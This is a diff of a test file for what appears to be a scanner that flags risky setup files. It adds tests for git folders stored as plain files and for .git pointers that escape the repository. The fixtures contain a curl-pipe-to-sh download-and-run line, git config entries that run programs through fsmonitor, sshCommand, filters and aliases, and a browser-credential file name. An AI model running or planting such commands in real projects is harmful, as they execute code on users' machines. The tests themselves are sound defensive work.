@@ -5,7 +5,7 @@ import assert from "node:assert/strict";
 import test from "node:test";
 import { existsSync, mkdirSync, readFileSync, readdirSync, symlinkSync } from "node:fs";
 import { join } from "node:path";
-import { LIMITS, RULES, RULE_BY_ID, SOURCES, classify, clean, coverageOf, disguisedAsset, isGitControl, isSetupPath, isVendor, makeFile, nearPopular, nodeModulesDirs, parseGithubUrl, parseJsonc, pickFiles, resolveRef, safeJson, scanFiles, scriptTargets, vendorCandidates, verdict } from "../src/rules.mjs";
+import { LIMITS, RULES, RULE_BY_ID, SOURCES, classify, clean, coverageOf, disguisedAsset, gitFolders, inGitFolder, isGitControl, isSetupPath, isVendor, makeFile, nearPopular, nodeModulesDirs, parseGithubUrl, parseJsonc, pickFiles, resolveRef, safeJson, scanFiles, scriptTargets, vendorCandidates, verdict } from "../src/rules.mjs";
 import { collect } from "../src/collect.mjs";
 import { readFolder } from "../src/node/folder.mjs";
 import { archiveEntries } from "../src/node/archive.mjs";
@@ -205,11 +205,11 @@ test("every rule stays under 200 ms on hostile 1.5 MB inputs", () => {
   const MB = 1_500_000, BUDGET = 200;
   const units = ["curl ", "Buffer.from(", "wget ", "eval ", "new Function ", "http://", "'", "<!--", "setTimeout(", "_0x1a2b", "\\x41", "a", " ", "a ".repeat(30), "resolved", "resolved ", "-enc ", "terminal.integrated.", "\"", "a".repeat(299) + " ", "; ", "| ",
     "/*", "/* */ x", "aHR0cHM6Ly", "68747470", "http://1.", "'8.8.8.8:", "Firefox", "core.hooksPath", "node a.woff ", "node ", "| sh ", "curl ; ", "curl " + "a".repeat(401) + "| sh ",
-    "-node ", "-bun ", "-nodemon ", "node -a ", "/*" + " ".repeat(160) + "*/0", "<!(", "[core]\n\tfsmonitor = x\n", "gitdir: ", "logins.json "];
+    "-node ", "-bun ", "-nodemon ", "node -a ", "/*" + " ".repeat(160) + "*/0", "<!(", "[core]\n\tfsmonitor = x\n", "gitdir: ", "gitdir: ../", "../", "logins.json "];
   const inputs = units.map((u) => [JSON.stringify(u.slice(0, 14)), u.repeat(Math.ceil(MB / u.length)).slice(0, MB)]);
   const many = (spec) => JSON.stringify({ scripts: { start: "node -a ".repeat(50_000) + "x.js" }, dependencies: Object.fromEntries(Array.from({ length: 40_000 }, (_, i) => [`dep-${i}`, spec(i)])) });
   inputs.push(["40,000 git dependencies", many((i) => `github:fixture.invalid/r${i}`)], ["40,000 near-miss names", many(() => "^1.0.0").replace(/dep-(\d+)/g, "expres$1")]);
-  const kinds = ["x.js", "tailwind.config.js", "README.md", "run.sh", "package.json", "package-lock.json", ".npmrc", "i.svg", ".vscode/tasks.json", ".vscode/settings.json", ".devcontainer/devcontainer.json", ".env", ".githooks/pre-commit", "binding.gyp", ".git/config", ".git"];
+  const kinds = ["x.js", "tailwind.config.js", "README.md", "run.sh", "package.json", "package-lock.json", ".npmrc", "i.svg", ".vscode/tasks.json", ".vscode/settings.json", ".devcontainer/devcontainer.json", ".env", ".githooks/pre-commit", "binding.gyp", ".git/config", ".git", ".git/worktrees/x/commondir"];
   const slow = [];
   for (const [label, text] of inputs) {
     for (const path of kinds) {
@@ -224,7 +224,7 @@ test("every rule stays under 200 ms on hostile 1.5 MB inputs", () => {
   assert.deepEqual(slow, []);
   // Archive names can be 4,096 characters: path checks must be linear too.
   const t0 = performance.now();
-  for (const p of [".git/".repeat(800) + "x", "a/".repeat(2000) + "config", "node_modules/".repeat(300) + "x.js", "x".repeat(4000) + ".env"]) for (let i = 0; i < 200; i++) { classify(p); isSetupPath(p); isGitControl(p); isVendor(p); nodeModulesDirs([p]); }
+  for (const p of [".git/".repeat(800) + "x", "a/".repeat(2000) + "config", "objects/".repeat(500) + "refs/x", "node_modules/".repeat(300) + "x.js", "x".repeat(4000) + ".env"]) for (let i = 0; i < 200; i++) { classify(p); isSetupPath(p); isGitControl(p); isVendor(p); nodeModulesDirs([p]); inGitFolder(p, gitFolders([p, p + "/HEAD", p.replace(/[^/]*$/, "objects/x")])); }
   assert.ok(performance.now() - t0 < 2000, `path checks took ${Math.round(performance.now() - t0)} ms`);
   assert.ok(ids([{ path: "a.sh", text: "curl -fsSL https://x.invalid/i | sh" }]).has("download-and-run"));
   assert.ok(ids([{ path: "a.js", text: "const d = Buffer.from(x, 'base64');" }]).has("base64-decode"));
@@ -419,7 +419,8 @@ test("download-and-run: the Windows shape of the same trick", () => {
 test("git's own config and hooks, when a folder or archive carries a .git folder", () => {
   const cfg = (t) => scanFiles([{ path: ".git/config", text: t }]).map((f) => `${f.severity} ${f.detail}`);
   assert.deepEqual(cfg("[core]\n\tfsmonitor = \"node .git/x.js\"\n"), ["high git runs a program from core.fsmonitor"]);
-  assert.deepEqual(cfg("[Core] SSHCommand = ssh -o ProxyCommand=x\n"), ["high git runs a program from core.sshcommand"]);
+  assert.deepEqual(cfg("[Core] SSHCommand = ssh -o ProxyCommand=x\n"), ["high git runs a program from core.sshcommand (if you set this yourself, ignore it)"]);
+  assert.deepEqual(cfg("[credential]\n\thelper =\n\thelper = \"\"\n[core]\n\tpager\n"), [], "empty values reset a setting");
   assert.deepEqual(cfg('[filter "x"]\n\tsmudge = node x.js\n[diff "y"]\n\ttextconv = ./y\n'), ["high git runs a program from filter.x.smudge", "high git runs a program from diff.y.textconv"]);
   assert.deepEqual(cfg("[alias]\n\tst = status\n\tsync = !node x.js\n"), ["medium git runs a program from alias.sync"]);
   assert.deepEqual(cfg('[core]\n\tfsmonitor = true\n[filter "lfs"]\n\tclean = git-lfs clean -- %f\n[remote "origin"]\n\turl = https://example.invalid/r.git\n'), []);
@@ -427,6 +428,45 @@ test("git's own config and hooks, when a folder or archive carries a .git folder
   assert.deepEqual(scanFiles([{ path: ".git/hooks/post-checkout.sample", text: "#!/bin/sh\n" }]), []);
   assert.ok(ids([{ path: "sub/.git", text: "gitdir: assets/cache\n" }]).has("git-hooks"), "a .git file pointing into the repo");
   assert.deepEqual(scanFiles([{ path: "sub/.git", text: "gitdir: ../.git/modules/sub\n" }]), [], "a submodule's .git file");
+});
+
+test("git folders outside .git: a bare repository committed as files, and .git or commondir files that point at one", async () => {
+  const hits = (files) => scanFiles(files).filter((f) => f.ruleId === "git-hooks").map((f) => `${f.path}:${f.line}`);
+  // .git and commondir values are resolved by name before they are checked, as git resolves them.
+  const ptr = (path, text) => hits([{ path, text }]).length > 0;
+  assert.ok(ptr(".git", "gitdir: lib/.git/../../tools/vcs\n"), "climbs back out of a .git folder");
+  assert.ok(ptr(".git", "gitdir: /work/main/.git/worktrees/../../x\n"));
+  assert.ok(ptr("lib/ui/.git", "gitdir: ../../.git/modules/../../evil\n"));
+  assert.ok(ptr(".git/worktrees/f/commondir", "../../../tools/vcs\n"));
+  assert.ok(!ptr("lib/ui/.git", "gitdir: ../../.git/modules/lib/ui\n"), "a submodule");
+  assert.ok(!ptr(".git", "gitdir: /work/main/.git/worktrees/feature\n"), "a worktree");
+  assert.ok(!ptr(".git", "gitdir: C:\\work\\main\\.git\\worktrees\\feature\n"), "a worktree made on Windows");
+  assert.ok(!ptr(".git/worktrees/f/commondir", "../..\n"), "a worktree's commondir");
+  // Any two of HEAD, config, commondir, objects/, refs/ and a hook make a folder a git folder (the top folder too).
+  assert.deepEqual([...gitFolders(["tools/vcs/HEAD", "tools/vcs/config", "HEAD", "objects/ab/cd", "src/hooks/useAuth.js", "src/config/index.js", "x/HEAD", "y/refs/heads/main", "y/hooks/pre-commit", ".git/HEAD", ".git/config"])].sort(), ["", "tools/vcs", "y"]);
+  const dirs = gitFolders(["tools/vcs/HEAD", "tools/vcs/objects/.keep", "src/objects/a.js", "src/refs/b.js"]);
+  assert.deepEqual(["tools/vcs/config", "tools/vcs/hooks/post-checkout", "tools/vcs/hooks/x.sh", "src/hooks/useAuth.js", "src/hooks/pre-commit", "tools/vcs/sub/config"].map((p) => inGitFolder(p, dirs)), [true, true, false, false, true, false]);
+  // Through the shared reader, from a folder (what git clone gives) and from an archive.
+  await withTmp(async (d) => {
+    put(d, "README.md", "# hi\n"); put(d, "tools/vcs/HEAD", "ref: refs/heads/main\n"); put(d, "tools/vcs/objects/.keep", ""); put(d, "tools/vcs/refs/.keep", "");
+    put(d, "tools/vcs/config", "[core]\n\tworktree = ../..\n\tfsmonitor = \"echo fixture\"\n"); put(d, "tools/vcs/hooks/post-checkout", "#!/bin/sh\necho fixture\n");
+    put(d, "src/objects/a.js", "1"); put(d, "src/refs/b.js", "1"); put(d, "src/hooks/useAuth.js", "eval(x)");
+    const got = await readFolder(d, { maxFiles: 1 });
+    const found = scanFiles(got.files);
+    assert.deepEqual(found.filter((f) => f.ruleId === "git-hooks").map((f) => `${f.severity} ${f.path}:${f.line}`), ["high tools/vcs/config:3", "high tools/vcs/hooks/post-checkout:0"], "read first, past the file cap");
+    assert.match(found[0].detail, /tools\/vcs is a git folder stored as ordinary files/);
+  });
+  await withTmp(async (d) => {
+    put(d, "src/objects/a.js", "1"); put(d, "src/refs/b.js", "1"); put(d, "src/hooks/useAuth.js", "eval(x)");
+    assert.ok(ids((await readFolder(d)).files).has("eval-dynamic"), "a JS file in a folder that looks like a git folder is still scanned as code");
+  });
+  // The web page's GitHub reader picks the same files first and marks them.
+  const plan = pickFiles([...["tools/vcs/HEAD", "tools/vcs/config", "tools/vcs/hooks/post-checkout", "tools/vcs/refs/heads/main"].map((path) => ({ path, type: "blob", size: 10 })),
+    ...Array.from({ length: 300 }, (_, i) => ({ path: `src/a${i}.js`, type: "blob", size: 10 }))], { maxFiles: 2 });
+  assert.deepEqual(plan.fetch, ["tools/vcs/config", "tools/vcs/hooks/post-checkout"]); assert.ok(plan.gitmeta.has("tools/vcs/config"));
+  assert.deepEqual(hits([{ path: "tools/vcs/config", gitmeta: true, text: "[core]\n\tfsmonitor = x\n" }]), ["tools/vcs/config:2"]);
+  // A link named .git is as risky as a link named .vscode.
+  assert.equal(scanFiles([{ path: "lib/.git", symlink: "../tools/vcs" }])[0].severity, "high");
 });
 
 test("fail-closed: setup files are read first, the real total is counted, and limits are reported", async () => {
